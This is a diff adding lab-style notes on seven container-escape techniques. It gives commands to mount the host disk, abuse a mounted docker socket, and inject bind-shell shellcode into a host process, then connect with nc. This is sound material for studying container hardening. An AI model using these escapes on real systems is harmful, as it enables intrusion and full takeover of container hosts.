@@ -1,3 +1,87 @@
+* https://www.panoptica.app/research/7-ways-to-escape-a-container
+
+ID | Techniques Name | Minimal Linux Capabilities
+-- | -- | --
+1 | Mount the host filesystem | SYS_ADMIN
+2 | Use a mounted docker socket | No capability is required
+3 | Process Injection | SYS_PTRACE
+4 | Adding a malicious kernel module | SYS_MODULE
+5 | Reading secrets from the host | DAC_READ_SEARCH
+6 | Overriding files on host | DAC_READ_SEARCH, DAC_OVERRIDE
+7 | Abusing notify on release | SYS_ADMIN, DAC_OVERRIDE
+
+1. Mount the host filesystem
+Commands to setup a vulnerable container
+```
+docker run -it --cap-drop=ALL --cap-add=SYS_ADMIN --security-opt apparmor=unconfined --device=/dev/:/ ubuntu bash
+```
+Note: you can find the host filesystem device by executing ‘lsblk’.
+
+Note: AppArmor protection disables ‘mount’ operation even if the SYS_ADMIN capability is assigned to container process. Thus, we disable AppArmor during a vulnerable container creation.
+
+TIP: You can see which AppArmor profile, if any, applies to container’s process by inspecting the ‘/proc/$$/attr/current’ file.
+
+Commands to escape the container
+```
+mount /dev/<DEVICE-FILE> /mnt
+ls /mnt
+```
+2. Use a mounted docker socket
+Commands to setup a vulnerable container
+```
+docker run -it --cap-drop=ALL -v /var/run/docker.sock:/run/docker.sock ubuntu bash
+
+docker run -it --cap-drop=ALL --cap-add=SETGID --cap-add=SETUID --cap-add=CHOWN --cap-add=FOWNER --cap-add=DAC_OVERRIDE -v /var/run/docker.sock:/run/docker.sock ubuntu bash
+```
+Commands to escape the container
+
+Create a privilege container with host filesystem mounted inside the container.
+```
+docker run -it --privileged -v /:/host/ ubuntu bash -c "chroot /host/"
+```
+In the command above we create a new privileged container that mounts the host files system and uses it to escape from the first container to the host.
+
+3. Process Injection
+TIP: you can validate which Linux namespaces are shared between the host and the container by executing ‘lsns’ command on both.
+The following tools should be installed within the container:
+```
+apt install vim # or any other editor
+apt install gcc
+apt install net-tools
+apt install netcat
+```
+    Required container's host setup:
+    The container's host should run a Python http server:
+```
+/usr/bin/python3 -m http.server 8080 & 
+```
+Commands to setup a vulnerable container
+```
+docker run -it --pid=host --cap-drop=ALL --cap-add=SYS_PTRACE --security-opt apparmor=unconfined ubuntu bash
+```
+Click for extra capabilities command
+
+Note: AppArmor protection disables ‘ptrace’ operation even if the SYS_PTRACE capability is assigned to the container process. Thus, we disable AppArmor during a vulnerable container creation.
+
+Commands to escape the container
+
+In this technique we use this [infect.c](https://github.com/0x00pf/0x00sec_code/blob/master/mem_inject/infect.c) code (by 0x00pf) to create an injector. We have also replaced the shellcode (lines 36-39) with the following shell code taken from https://www.exploit-db.com/exploits/41128 and changed the ‘SHELLCODE_SIZE’ (line 33) to 87.
+```
+"\x48\x31\xc0\x48\x31\xd2\x48\x31\xf6\xff\xc6\x6a\x29\x58\x6a\x02\x5f\x0f\x05\x48\x97\x6a\x02\x66\xc7\x44\x24\x02\x15\xe0\x54\x5e\x52\x6a\x31\x58\x6a\x10\x5a\x0f\x05\x5e\x6a\x32\x58\x0f\x05\x6a\x2b\x58\x0f\x05\x48\x97\x6a\x03\x5e\xff\xce\xb0\x21\x0f\x05\x75\xf8\xf7\xe6\x52\x48\xbb\x2f\x62\x69\x6e\x2f\x2f\x73\x68\x53\x48\x8d\x3c\x24\xb0\x3b\x0f\x05"
+```
+Use the commands bellow to escape the container:
+
+# List process that runs on the host and container.
+```
+ps -eaf | grep "/usr/bin/python3 -m http.server 8080" | head -n 1
+# Copy and paste the payload from inject.c
+vim inject.c
+gcc -o inject inject.c
+# Inject the shellcode payload that will open a listener over port 5600
+./inject <PID>
+# Bind over port 5600
+nc <HOST-IP> 5600
+```
 #### Seccomp
 Seccomp, short for secure computing mode, is a Linux
 kernel feature that allows a process to specify the system calls
